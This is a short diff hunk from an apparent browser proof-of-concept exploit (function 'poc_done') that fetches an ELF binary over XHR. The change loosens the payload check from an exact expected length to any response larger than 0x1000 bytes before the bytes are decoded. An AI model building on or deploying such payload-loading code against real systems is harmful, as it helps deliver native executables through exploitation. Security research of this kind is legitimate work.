@@ -2089,7 +2089,7 @@ function poc_done() {
               x2.send(null);
               const st2 = x2.status;
               const tt = x2.responseText;
-              if ((st2 === 200 || st2 === 0) && typeof tt === 'string' && tt.length === P756_ELF_LEN) {
+              if ((st2 === 200 || st2 === 0) && typeof tt === 'string' && tt.length > 0x1000) {
                 const out = new Uint8Array(tt.length);
                 for (let i = 0; i < tt.length; i++) out[i] = tt.charCodeAt(i) & 0xff;
                 elfBytes = out;
